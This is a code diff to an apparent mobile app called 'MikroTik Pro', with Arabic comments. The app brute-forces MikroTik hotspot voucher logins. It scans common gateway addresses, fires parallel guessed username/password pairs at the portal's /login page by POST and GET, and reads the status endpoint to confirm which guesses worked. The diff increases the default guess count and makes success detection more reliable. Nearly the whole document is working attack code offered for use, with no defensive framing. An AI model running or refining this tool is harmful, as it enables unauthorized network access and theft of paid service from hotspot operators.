@@ -34,7 +34,7 @@ export default function App() {
   const [passSuffix, setPassSuffix] = useState('');
   const [passCharSet, setPassCharSet] = useState('1');
   
-  const [attempts, setAttempts] = useState('50');
+  const [attempts, setAttempts] = useState('100');
   const [parallel, setParallel] = useState(5);
   const [waitDelay, setWaitDelay] = useState(0.5);
   const [isRelaxMode, setIsRelaxMode] = useState(false);
@@ -99,48 +99,54 @@ export default function App() {
     return null;
   };
 
+  // 🌟 دالة فحص حالة الدخول (تدعم yes, true, on, 1)
+  const isLoggedIn = (st) => {
+    if (!st) return false;
+    const val = st.logged_in;
+    return val === true || val === 'true' || val === '1' || val === 'yes' || val === 'on';
+  };
+
+  // 🌟 دالة تحليل الوقت (تتجاهل المسافات)
   const parseUptime = (s) => {
     if (!s) return -1;
-    const m = s.match(/^(?:(\d+)d)?(?:(\d+)h)?(?:(\d+)m)?(?:(\d+)s)?$/);
+    const cleanStr = String(s).replace(/\s+/g, '');
+    const m = cleanStr.match(/^(?:(\d+)d)?(?:(\d+)h)?(?:(\d+)m)?(?:(\d+)s)?$/);
     if (!m) return -1;
     return (parseInt(m[1]||0) * 86400) + (parseInt(m[2]||0) * 3600) + (parseInt(m[3]||0) * 60) + parseInt(m[4]||0);
   };
 
   const getStatus = async (baseUrl) => {
     try {
-      const res = await fetch(baseUrl + STATUS_PATH, { 
-        headers: { 'Accept': 'application/json', 'User-Agent': USER_AGENT },
-        credentials: 'include'
-      });
+      const res = await fetch(baseUrl + STATUS_PATH, { headers: { 'Accept': 'application/json', 'User-Agent': USER_AGENT } });
       const text = await res.text();
       const s = text.indexOf('{'), e = text.lastIndexOf('}');
-      if (s !== -1 && e > s) return JSON.parse(text.substring(s, e + 1));
+      if (s !== -1 && e > s) {
+        try { return JSON.parse(text.substring(s, e + 1)); } catch(err) { return null; }
+      }
       return null;
     } catch { return null; }
   };
 
-  // 🌟 المحرك المحدث ليطابق بايثون V14 (كوكيز + POST + GET)
   const checkVoucher = async (voucher, baseUrl) => {
     const { username, password } = voucher;
     const before = await getStatus(baseUrl);
-    const beforeActive = before && (before.logged_in === true || before.logged_in === 'true' || before.logged_in === '1');
-    const beforeUptime = before ? parseUptime(String(before.uptime || '').trim()) : -1;
+    const beforeActive = isLoggedIn(before);
+    const beforeUptime = before ? parseUptime(before.uptime) : -1;
 
-    // 1. محاولة POST (مع الكوكيز)
     try {
       await fetch(baseUrl + '/login', {
         method: 'POST',
         headers: { 
           'Content-Type': 'application/x-www-form-urlencoded',
           'User-Agent': USER_AGENT,
+          'Referer': baseUrl + '/login',
+          'Origin': baseUrl,
           'Cookie': `username=${encodeURIComponent(username)}; password=${encodeURIComponent(password)}`
         },
-        body: `username=${encodeURIComponent(username)}&password=${encodeURIComponent(password)}&dst=${encodeURIComponent(baseUrl + '/')}`,
-        credentials: 'include'
+        body: `username=${encodeURIComponent(username)}&password=${encodeURIComponent(password)}&dst=${encodeURIComponent(baseUrl + '/')}&popup=true`
       });
     } catch (e) {}
 
-    // فحص سريع
     const checks = [0, 150, 400];
     for (let i = 0; i < checks.length; i++) {
       if (i > 0) await new Promise(r => setTimeout(r, checks[i] - checks[i-1]));
@@ -148,24 +154,19 @@ export default function App() {
       if (!st) continue;
       
       const u = String(st.username || '').trim();
-      const nowActive = st.logged_in === true || st.logged_in === 'true' || st.logged_in === '1';
-      const nowUptime = parseUptime(String(st.uptime || '').trim());
+      const nowActive = isLoggedIn(st);
+      const nowUptime = parseUptime(st.uptime);
       
       if (u && u === username) return { success: true, status: st };
       if (nowActive && beforeUptime > 30 && nowUptime >= 0 && nowUptime <= FRESH_UPTIME_SECONDS) return { success: true, status: st };
       if (nowActive && !beforeActive && nowUptime >= 0 && nowUptime <= FRESH_UPTIME_SECONDS) return { success: true, status: st };
     }
 
-    // 2. محاولة GET (كما في كود بايثون الأصلي)
     try {
       const getUrl = `${baseUrl}/login?username=${encodeURIComponent(username)}&password=${encodeURIComponent(password)}&dst=${encodeURIComponent(baseUrl + '/')}`;
       await fetch(getUrl, {
         method: 'GET',
-        headers: { 
-          'User-Agent': USER_AGENT,
-          'Cookie': `username=${encodeURIComponent(username)}; password=${encodeURIComponent(password)}`
-        },
-        credentials: 'include'
+        headers: { 'User-Agent': USER_AGENT, 'Referer': baseUrl + '/login' }
       });
     } catch (e) {}
 
@@ -173,8 +174,8 @@ export default function App() {
     const st = await getStatus(baseUrl);
     if (st) {
       const u = String(st.username || '').trim();
-      const nowActive = st.logged_in === true || st.logged_in === 'true' || st.logged_in === '1';
-      const nowUptime = parseUptime(String(st.uptime || '').trim());
+      const nowActive = isLoggedIn(st);
+      const nowUptime = parseUptime(st.uptime);
       if (u && u === username) return { success: true, status: st };
       if (nowActive && beforeUptime > 30 && nowUptime >= 0 && nowUptime <= FRESH_UPTIME_SECONDS) return { success: true, status: st };
       if (nowActive && !beforeActive && nowUptime >= 0 && nowUptime <= FRESH_UPTIME_SECONDS) return { success: true, status: st };
@@ -183,6 +184,7 @@ export default function App() {
     return { success: false, status: null };
   };
 
+  // 🌟 دالة الاكتشاف الجديدة (تفحص محتوى الصفحة)
   const handleVerify = async () => {
     setLogs("⏳ جاري فحص الشبكة تلقائياً...");
     const targets = ['t.net', '7.7.7.7', '10.0.0.1', '10.5.50.1', '192.168.1.1', '192.168.0.1', '192.168.8.1', '192.168.43.1'];
@@ -190,15 +192,16 @@ export default function App() {
     for (let target of targets) {
       try {
         const testUrl = target.startsWith('http') ? target : `http://${target}`;
-        const status = await getStatus(testUrl);
-        if (status && (status.logged_in !== undefined || status.uptime !== undefined)) {
+        const res = await fetch(testUrl + STATUS_PATH, { headers: { 'Accept': 'application/json', 'User-Agent': USER_AGENT } });
+        const text = await res.text();
+        if (text.includes('logged_in') || text.includes('uptime') || text.includes('"ip"')) {
           setUrl(`${testUrl}/login`);
           setLogs(`✅ تم اكتشاف شبكة الهوت سبوت بنجاح!\nالرابط: ${testUrl}/login`);
           return;
         }
       } catch (e) {}
     }
-    setLogs('⚠️ لم يتم اكتشاف الرابط تلقائياً. أدخله يدوياً.');
+    setLogs('⚠️ لم يتم اكتشاف الرابط تلقائياً. أدخله يدوياً (مثال: http://t.net/login)');
   };
 
   const openBrowser = () => {
@@ -230,12 +233,16 @@ export default function App() {
   const startEngine = async () => {
     if (isRunning) return;
     setIsRunning(true); setIsPaused(false); setFoundCards([]); stopRef.current = false; pauseRef.current = false;
-    const baseUrl = url.trim().startsWith('http') ? url.trim().replace('/login', '') : 'http://' + url.trim().replace('/login', '');
-    const count = parseInt(attempts) || 50;
+    
+    let baseUrl = url.trim();
+    if (!baseUrl.startsWith('http')) baseUrl = 'http://' + baseUrl;
+    baseUrl = baseUrl.split('/login')[0];
+    
+    const count = parseInt(attempts) || 100;
     const par = parseInt(parallel) || 5;
     const delayMs = (parseFloat(waitDelay) || 0.5) * 1000;
     
-    setLogs(`بدء المحرك الحقيقي...\nعمال: ${par}\nانتظار: ${waitDelay}s`);
+    setLogs(`بدء المحرك...\nعمال: ${par}\nانتظار: ${waitDelay}s`);
 
     const worker = async () => {
       while (!stopRef.current) {
@@ -276,7 +283,7 @@ export default function App() {
     <SafeAreaView style={styles.container}>
       <ScrollView contentContainerStyle={styles.scroll}>
         <Text style={styles.headerTitle}>MikroTik Pro</Text>
-        <Text style={styles.headerSub}>النسخة الشاملة V14 (حقيقي)</Text>
+        <Text style={styles.headerSub}>النسخة الحقيقية V14</Text>
 
         <View style={styles.card}>
           <Text style={styles.cardTitle}>① إعدادات الشبكة</Text>
@@ -285,7 +292,7 @@ export default function App() {
             <TouchableOpacity style={styles.btnVerify} onPress={handleVerify}><Text style={styles.btnText}>🔍 تحقق تلقائي</Text></TouchableOpacity>
             <TouchableOpacity style={styles.btnLogin} onPress={openBrowser}><Text style={styles.btnText}>🌐 دخول للصفحة</Text></TouchableOpacity>
           </View>
-          <TextInput style={styles.input} value={networkName} onChangeText={setNetworkName} placeholder="اسم الشبكة (لحفظ المحاولات)" />
+          <TextInput style={styles.input} value={networkName} onChangeText={setNetworkName} placeholder="اسم الشبكة" />
         </View>
 
         <View style={styles.card}>
